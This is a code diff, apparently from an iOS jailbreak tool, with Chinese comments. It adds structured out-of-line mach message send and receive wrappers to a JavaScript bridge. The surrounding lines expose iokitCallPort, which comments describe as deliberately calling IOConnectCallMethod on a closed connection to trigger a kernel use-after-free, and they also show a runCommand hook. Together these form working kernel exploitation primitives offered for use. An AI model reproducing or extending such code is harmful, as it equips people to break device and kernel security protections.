@@ -657,6 +657,168 @@ static NSString *machMsgRecvNative(long port, unsigned long long size, long time
     return [NSString stringWithFormat:@"{\"ok\":%d,\"kr\":%d,\"buf\":\"%@\"}",
             kr == MACH_MSG_SUCCESS, (int)kr, [d base64EncodedStringWithOptions:0]];
 }
+
+// ============================================================
+//  V2.4.36 结构化 OOL mach 消息封装（Ry-JB 论坛 #24 P1，承接 #22 缺口②）
+//  为什么新增而不是改 machMsgSend/Recv：旧签名 (port,hex,size) 已被 #22 V2–V4
+//  回归脚本使用，保持兼容；新封装专门解决"调用方自己拼 12B ool descriptor 太易错"。
+//  xnu LP64 布局（message.h 已核对，勿凭记忆改）：
+//    mach_msg_header_t          = 24B {bits,size,remote,local,voucher,id}
+//    mach_msg_body_t            =  4B {descriptor_count}
+//    mach_msg_ool_descriptor_t  = 16B {void*address(8), deallocate:8,copy:8,pad1:8,type:8, size(4)}
+//    MACH_MSG_OOL_DESCRIPTOR=1 / MACH_MSG_PHYSICAL_COPY=0 / MACH_MSGH_BITS_COMPLEX=0x80000000U
+//  ★ 关键：用 struct 赋值后 memcpy 到精确偏移，不让编译器为 descriptor 数组插 padding
+//    （header 24 + body 4 = 28，天然 8 对齐；ool 数组紧随其后，每 16B 一条）。
+//  安全：ool.addr 用十六进制串（与 memAlloc/memWrite 一致），必须 <2^53（JS Number 安全）；
+//        发送用 MACH_SEND_MSG 不 deallocate（descriptor.deallocate=0，避免内核回收 memAlloc 的页）；
+//        接收用 MACH_RCV_MSG|MACH_RCV_TIMEOUT，超时返 0x10000003 不挂 eval；整编上限 64KB。
+// ============================================================
+static NSString *ryMachKrName(int kr) {
+    switch ((mach_msg_return_t)kr) {
+        case MACH_MSG_SUCCESS:          return @"MACH_MSG_SUCCESS";
+        case MACH_RCV_TIMED_OUT:        return @"MACH_RCV_TIMED_OUT";
+        case MACH_RCV_INTERRUPTED:      return @"MACH_RCV_INTERRUPTED";
+        case MACH_RCV_PORT_DIED:        return @"MACH_RCV_PORT_DIED";
+        case MACH_RCV_HEADER_ERROR:     return @"MACH_RCV_HEADER_ERROR";
+        case MACH_RCV_BODY_ERROR:       return @"MACH_RCV_BODY_ERROR";
+        case MACH_RCV_TOO_LARGE:        return @"MACH_RCV_TOO_LARGE";
+        case MACH_SEND_TIMED_OUT:       return @"MACH_SEND_TIMED_OUT";
+        case MACH_SEND_INTERRUPTED:     return @"MACH_SEND_INTERRUPTED";
+        case MACH_SEND_INVALID_DEST:    return @"MACH_SEND_INVALID_DEST";
+        case MACH_SEND_TOO_LARGE:       return @"MACH_SEND_TOO_LARGE";
+        case MACH_SEND_MSG_TOO_SMALL:   return @"MACH_SEND_MSG_TOO_SMALL";
+        case KERN_INVALID_ARGUMENT:     return @"KERN_INVALID_ARGUMENT";
+        case KERN_INVALID_ADDRESS:      return @"KERN_INVALID_ADDRESS";
+        case KERN_PROTECTION_FAILURE:   return @"KERN_PROTECTION_FAILURE";
+        default:                        return @"UNKNOWN";
+    }
+}
+// opts: {port:number, msghId?:number(默认 0x4f4c), ool:[{addr:"0x…", size:number}], timeoutMs?:number}
+// ool 项最多 8 条，size 1..65536，整条消息 <= 64KB。addr 必须是可写用户地址（一般 memAlloc 得来）。
+static NSString *machMsgSendOolNative(NSDictionary *opts) {
+    if (![opts isKindOfClass:[NSDictionary class]])
+        return @"{\"ok\":false,\"error\":\"opts must be an object {port,msghId?,ool:[{addr,size}],timeoutMs?}\"}";
+    long port = [opts[@"port"] longValue];
+    if (port <= 0) return @"{\"ok\":false,\"error\":\"port must be >0 (portAlloc+portInsertRight 自环)\"}";
+    NSArray *ool = opts[@"ool"];
+    if (![ool isKindOfClass:[NSArray class]] || ool.count == 0 || ool.count > 8)
+        return @"{\"ok\":false,\"error\":\"ool must be an array of 1..8 {addr,size} entries\"}";
+    const NSUInteger HK = sizeof(mach_msg_header_t);   // 24 (LP64)
+    const NSUInteger BK = sizeof(mach_msg_body_t);     // 4
+    const NSUInteger DK = sizeof(mach_msg_ool_descriptor_t); // 16 (LP64)
+    NSUInteger total = HK + BK + DK * ool.count;
+    if (total > 65536) return @"{\"ok\":false,\"error\":\"message too large (>64KB)\"}";
+    NSMutableData *mb = [NSMutableData dataWithLength:total];
+    unsigned char *base = (unsigned char *)[mb mutableBytes];
+    memset(base, 0, total);
+    mach_msg_header_t hdr; memset(&hdr, 0, sizeof(hdr));
+    hdr.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, MACH_MSG_TYPE_MAKE_SEND) | MACH_MSGH_BITS_COMPLEX;
+    hdr.msgh_size = (mach_msg_size_t)total;
+    hdr.msgh_remote_port = (mach_port_t)port;
+    // local port 留给调用方在 opts.remotePort 指定（可选）；自发自收时用同一个 port 也合法
+    long localP = [opts[@"localPort"] longValue];
+    hdr.msgh_local_port = (localP > 0) ? (mach_port_t)localP : MACH_PORT_NULL;
+    hdr.msgh_id = (mach_msg_id_t)(opts[@"msghId"] ? [opts[@"msghId"] longValue] : 0x4f4c);
+    memcpy(base, &hdr, HK);
+    mach_msg_body_t body; memset(&body, 0, sizeof(body));
+    body.msgh_descriptor_count = (mach_msg_size_t)ool.count;
+    memcpy(base + HK, &body, BK);
+    NSUInteger i = 0;
+    for (id item in ool) {
+        if (![item isKindOfClass:[NSDictionary class]])
+            return @"{\"ok\":false,\"error\":\"ool entry must be {addr,size}\"}";
+        NSString *addrHex = item[@"addr"];
+        unsigned long long addr = (unsigned long long)objcHexToPtr(addrHex);
+        unsigned long long sz = [item[@"size"] unsignedLongLongValue];
+        if (addr == 0) {
+            return [NSString stringWithFormat:@"{\"ok\":false,\"error\":\"ool[%lu] bad addr (need 0x… hex)\"}", (unsigned long)i];
+        }
+        if (sz == 0 || sz > 65536) {
+            return [NSString stringWithFormat:@"{\"ok\":false,\"error\":\"ool[%lu] size must be 1..65536\"}", (unsigned long)i];
+        }
+        mach_msg_ool_descriptor_t d; memset(&d, 0, sizeof(d));
+        d.address = (void *)(uintptr_t)addr;
+        d.deallocate = 0;                 // 不交给内核回收，调用方 memFree 自己管
+        d.copy = MACH_MSG_PHYSICAL_COPY;  // 物理拷贝，避免 virtual copy 的语义分歧
+        d.type = MACH_MSG_OOL_DESCRIPTOR;
+        d.size = (mach_msg_size_t)sz;
+        memcpy(base + HK + BK + DK * i, &d, DK);
+        i++;
+    }
+    long timeoutMs = [opts[@"timeoutMs"] longValue];
+    mach_msg_timeout_t to = (timeoutMs > 0) ? (mach_msg_timeout_t)timeoutMs : MACH_MSG_TIMEOUT_NONE;
+    mach_msg_option_t option = MACH_SEND_MSG | ((timeoutMs > 0) ? MACH_SEND_TIMEOUT : 0);
+    mach_msg_return_t kr = mach_msg((mach_msg_header_t *)base, option,
+                                    (mach_msg_size_t)total, 0, MACH_PORT_NULL, to, MACH_PORT_NULL);
+    return [NSString stringWithFormat:
+            @"{\"ok\":%d,\"kr\":%d,\"krName\":\"%@\",\"sentSize\":%lu,\"oolCount\":%lu}",
+            kr == MACH_MSG_SUCCESS, (int)kr, ryMachKrName((int)kr),
+            (unsigned long)total, (unsigned long)ool.count];
+}
+// opts: {port:number, maxSize:number(20..65536), timeoutMs:number(1..60000)}
+// 返回整条消息 base64 + 按 descriptor 抽出的每个 OOL 区 {b64,size,type}。
+static NSString *machMsgRecvOolNative(NSDictionary *opts) {
+    if (![opts isKindOfClass:[NSDictionary class]])
+        return @"{\"ok\":false,\"error\":\"opts must be an object {port,maxSize,timeoutMs}\"}";
+    long port = [opts[@"port"] longValue];
+    unsigned long long maxSize = [opts[@"maxSize"] unsignedLongLongValue];
+    long timeoutMs = [opts[@"timeoutMs"] longValue];
+    if (port <= 0) return @"{\"ok\":false,\"error\":\"port must be >0\"}";
+    if (maxSize < 20 || maxSize > 65536) return @"{\"ok\":false,\"error\":\"maxSize must be 20..65536\"}";
+    if (timeoutMs <= 0 || timeoutMs > 60000) return @"{\"ok\":false,\"error\":\"timeoutMs must be 1..60000\"}";
+    void *buf = calloc(1, (size_t)maxSize);
+    if (!buf) return @"{\"ok\":false,\"error\":\"alloc fail\"}";
+    mach_msg_return_t kr = mach_msg((mach_msg_header_t *)buf,
+        MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, (mach_msg_size_t)maxSize,
+        (mach_port_t)port, (mach_msg_timeout_t)timeoutMs, MACH_PORT_NULL);
+    NSMutableString *out = [NSMutableString stringWithCapacity:256];
+    [out appendFormat:@"{\"ok\":%d,\"kr\":%d,\"krName\":\"%@\"",
+        kr == MACH_MSG_SUCCESS, (int)kr, ryMachKrName((int)kr)];
+    if (kr == MACH_MSG_SUCCESS) {
+        mach_msg_header_t hdr; memcpy(&hdr, buf, sizeof(hdr));
+        NSUInteger msgSize = hdr.msgh_size;
+        if (msgSize > (NSUInteger)maxSize) msgSize = (NSUInteger)maxSize;
+        NSData *whole = [NSData dataWithBytes:buf length:msgSize];
+        [out appendFormat:@",\"buf\":\"%@\",\"msgSize\":%lu,\"msghId\":%d,\"complex\":%d",
+            [whole base64EncodedStringWithOptions:0], (unsigned long)msgSize,
+            (int)hdr.msgh_id, (hdr.msgh_bits & MACH_MSGH_BITS_COMPLEX) ? 1 : 0];
+        NSMutableArray *descs = [NSMutableArray array];
+        const NSUInteger HK = sizeof(mach_msg_header_t), BK = sizeof(mach_msg_body_t);
+        const NSUInteger DK = sizeof(mach_msg_ool_descriptor_t);
+        if ((hdr.msgh_bits & MACH_MSGH_BITS_COMPLEX) && msgSize >= HK + BK) {
+            mach_msg_body_t body; memcpy(&body, (unsigned char *)buf + HK, BK);
+            NSUInteger n = body.msgh_descriptor_count;
+            if (n > 8) n = 8;  // 防越界：桥侧最多解析 8 条
+            for (NSUInteger i = 0; i < n; i++) {
+                NSUInteger off = HK + BK + DK * i;
+                if (off + DK > msgSize) break;
+                mach_msg_ool_descriptor_t d; memcpy(&d, (unsigned char *)buf + off, DK);
+                NSMutableDictionary *dm = [NSMutableDictionary dictionary];
+                dm[@"type"] = @((unsigned)d.type);
+                dm[@"size"] = @((unsigned long long)d.size);
+                // 内核接收后把 d.address 重写为指向同一缓冲区内的负载区（通常在所有 descriptor 之后，
+                // 不保证紧跟本条），故按 [d.address, d.address+size) ⊆ [buf, buf+msgSize) 校验，
+                // 而不是 off+DK（后者在多条 OOL 时会把第 2 条以后全判越界）。
+                uintptr_t pAddr = (uintptr_t)d.address;
+                uintptr_t bLo = (uintptr_t)buf, bHi = bLo + msgSize;
+                if (d.type == MACH_MSG_OOL_DESCRIPTOR && d.address && d.size > 0
+                    && d.size <= 65536 && pAddr >= bLo && pAddr < bHi
+                    && (uint64_t)d.size <= (uint64_t)(bHi - pAddr)) {
+                    NSData *payload = [NSData dataWithBytes:d.address length:d.size];
+                    dm[@"b64"] = [payload base64EncodedStringWithOptions:0];
+                }
+                [descs addObject:dm];
+            }
+        }
+        NSData *jd = [NSJSONSerialization dataWithJSONObject:descs options:0 error:nil];
+        NSString *js = jd ? [[NSString alloc] initWithData:jd encoding:NSUTF8StringEncoding] : @"[]";
+        [out appendFormat:@",\"ool\":%@,\"descriptorCount\":%lu", js, (unsigned long)descs.count];
+    }
+    [out appendString:@"}"];
+    free(buf);
+    return out;
+}
+
 // ★ 打通 Tier 1 内核竞态：直接对 port name 发 IOConnectCallMethod，**跳过 ryConnProblem 用户态体检**。
 //   使用侧拿"已 iokitClose 的 conn 数字"强行发内核调用 → 内核 ipc_port 已释放仍被 send-right 解引用 → UAF。
 //   返回对象 {ret, ok, outputs, inCount}（与 iokitCall 形态一致，JS 侧取 .ret/.ok）。
@@ -3549,6 +3711,9 @@ ctx[@"runCommand"]=^NSString*(NSString *cmd){
             // V2.4.35：mach OOL 消息收发（超时版）——timeout 是 mach_msg 第 6 形参，MACH_RCV_TIMEOUT 实现，不再挂死 eval
             ctx[@"machMsgSend"]    = ^(NSNumber *p, NSString *hex, NSNumber *sz){ return machMsgSendNative([p longValue], hex, [sz unsignedLongLongValue]); };
             ctx[@"machMsgRecv"]    = ^(NSNumber *p, NSNumber *sz, NSNumber *t){ return machMsgRecvNative([p longValue], [sz unsignedLongLongValue], [t longValue]); };
+            // V2.4.36：结构化 OOL 封装（#24 P1）——旧两个签名保留不动，供 A/B 回归对照
+            ctx[@"machMsgSendOol"] = ^(NSDictionary *opts){ return machMsgSendOolNative(opts); };
+            ctx[@"machMsgRecvOol"] = ^(NSDictionary *opts){ return machMsgRecvOolNative(opts); };
             // ★ 打通 Tier 1：直接对 port name（含已 iokitClose 的 conn）发 IOConnectCallMethod，跳过 ryConnProblem 拦截
             ctx[@"iokitCallPort"]  = ^(NSNumber *conn, NSNumber *sel, NSArray *inp){ return iokitCallPortNative([conn longValue], [sel unsignedIntValue], inp); };
 
